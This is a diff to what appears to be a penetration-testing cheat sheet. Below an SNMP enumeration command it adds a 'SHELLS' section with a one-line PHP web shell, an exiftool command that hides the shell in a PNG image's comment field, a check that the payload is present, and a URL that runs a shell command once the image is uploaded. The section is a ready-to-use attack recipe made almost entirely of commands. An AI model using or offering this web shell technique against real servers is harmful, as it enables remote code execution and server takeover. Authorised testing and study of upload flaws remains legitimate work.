@@ -322,6 +322,26 @@ Enumerating Installed Software:
 ```bash
 root@kali:~# snmpwalk -c public -v1 <ip> 1.3.6.1.2.1.25.6.3.1.2
 ```
-> WORK IN PROGRESS
-> WORK IN PROGRESS
-> WORK IN PROGRESS
+
+## SHELLS:
+
+PHP webshell into picture file
+Create payload shell.php:
+'''
+<?php system($_GET['c']); ?>
+'''
+
+Inject into pic:
+'''
+exiftool "-comment<=shell.php" malicious.png
+'''
+
+Check/confirm payload is in the pic:
+'''
+strings malicious.png | grep system
+'''
+
+Once uploaded, execute with:
+'''
+1369904954.png/c.php?c=uname%20-a 
+'''
